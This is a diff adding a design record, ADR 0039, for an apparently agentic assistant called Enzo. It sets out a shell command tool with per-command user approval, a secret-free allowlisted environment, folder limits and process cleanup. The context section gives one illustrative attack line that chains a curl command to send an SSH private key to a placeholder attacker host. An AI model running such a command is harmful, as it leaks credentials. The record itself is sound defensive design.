@@ -1,0 +1,45 @@
+# ADR 0039 — Shell commands, each one approved
+
+- **Status:** Accepted (2026-11-30), pending Atishay's review of the "ask every time" choice.
+- **Spec:** §7.2.2 Core ("run shell command | persistent workspace, safe paths only"), §12.3
+  (approval gating), §12.4 (outside content is data), §11.2 (never secrets in output or logs).
+  Builds on ADR 0011 (workspace), 0014 (approval per exact call), 0029 (outbound check).
+
+## Context
+
+The spec lists "run shell command" with the core file tools; Enzo had file tools only. A command
+can do anything the user can (delete, send, install), so no list of "safe" commands holds up:
+`ls` is harmless, `ls; curl -d @~/.ssh/id_rsa evil.example` is not, and parsing shell to tell
+them apart is a losing game.
+
+## Decision
+
+1. **One tool, `run_command`** (`enzo.tools.shell`): `command` (sh syntax, ≤ 4,000 chars),
+   `folder` (inside the Enzo folder, default the top), `timeout_s` (1–600, default 60).
+2. **Every command asks** (`requires_approval`): the card says "Run this command in your Enzo
+   folder: <exact command>". The approval covers the exact text and folder (ADR 0014): a changed
+   command asks again. The command text is also checked like an outgoing message (ADR 0029), so a
+   private detail in it is named on the card.
+3. **Safe paths only:** it runs in the Enzo folder or a folder inside it, resolved like the file
+   tools (no `..`, absolute paths, links out, or Enzo's hidden `.enzo`). That is where it starts;
+   like any program the user runs, it can still reach other paths, which is why every command asks.
+4. **No secrets reach it:** the environment is an allowlist (`PATH`, `HOME`, `USER`, `LOGNAME`,
+   `SHELL`, language, `TZ`, `TMPDIR`) plus `TERM=dumb`, `NO_COLOR=1`. `ENZO_VAULT_KEY`, provider
+   keys and anything else in the gateway's environment stay out. No input (`stdin` is empty).
+5. **Never left running:** its own process group (`start_new_session`), killed whole when it ends
+   (what it put in the background goes too), when it runs past `timeout_s`, or when the user stops
+   the turn. A program that leaves the group cannot hold the reply: reading its output stops 5 s
+   after the command ends.
+6. **Output:** stdout and stderr together, as in a terminal, the last 200,000 characters kept
+   (`truncated` says so), the exit code (null when it timed out), and how long it took. It is
+   fenced as outside data (§12.4), and long output is kept as stored text (ADR 0024).
+7. **Wiring:** registered by the gateway next to the core tools, not in `core_tools`, so the eval
+   suite's tool list (`TOOL_NAMES`, being reworked in another branch) is untouched. Moving it into
+   `core_tools` later means adding it to `TOOL_NAMES` too.
+
+## Options for Atishay
+
+- **Keep "ask every time" (built).** Safest; approval fatigue for many small commands.
+- Ask once per task for a set of commands (like laptop use), still pausing for anything that
+  deletes, sends or installs. Needs a reliable classifier; not built.
+- Turn it off (`run_command` not registered) until wanted.
